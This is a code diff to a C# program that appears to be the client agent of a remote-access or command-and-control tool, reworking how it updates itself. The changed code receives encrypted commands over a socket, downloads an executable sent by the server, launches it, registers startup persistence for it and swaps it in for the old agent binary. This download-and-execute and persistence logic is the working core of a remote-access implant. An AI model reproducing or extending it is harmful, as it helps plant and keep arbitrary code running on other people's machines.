@@ -42,24 +42,29 @@ internal class Program
         {
             answer = MF.ConvertToReadableMessage(answer);
             answer = Encoding.UTF8.GetString(Skey.DecryptWithBase64(answer));
-            if (answer == "update")
+            if (answer == "update") // old agent
             {
                 Console.WriteLine("update");
                 string[] InitialProgramData = net.ReceiveDecryptedMessageToString().Split("<|>");
                 int FileSize = int.Parse(InitialProgramData[0]);
-                string NameOfFile = InitialProgramData[1];
+                string NameOfFile = "test.exe"; //InitialProgramData[1];
                 var ns = new NetworkStream(sock);
                 net.DownloadAsync(ns, destinationPath, NameOfFile).GetAwaiter().GetResult();
-                Process.Start(System.IO.Path.Combine(destinationPath, NameOfFile));
-                SystemFunctions.SetBasicPersistance(Path.Combine(destinationPath, NameOfFile), NameOfFile);
+                SystemFunctions.SetBasicPersistance(Path.Combine(destinationPath, "Agent.exe"), "Agent.exe");
+                sock.Close();
+                Console.WriteLine();
+                SystemFunctions.RunAnyApplication(NameOfFile, "REPLACE_OLD");
+                Thread.Sleep(1000);
+                File.Move(NameOfFile, "Agent.exe");
             }
-            if (answer == "none")
+            if (answer == "none") // new agent
             {
                 Console.WriteLine("none");
                 InterruptHandle.StartUpCheckForInterrupts(net);
                 if (args.Length > 0) {
-                    if (args[1] == "REPLACE_OLD") {
+                    if (args[0] == "REPLACE_OLD") {
                         Console.WriteLine("REPLACE_OLD");
+                        File.Move("Agent.exe", "Agent_Old.exe");
                     }
                 }
             }
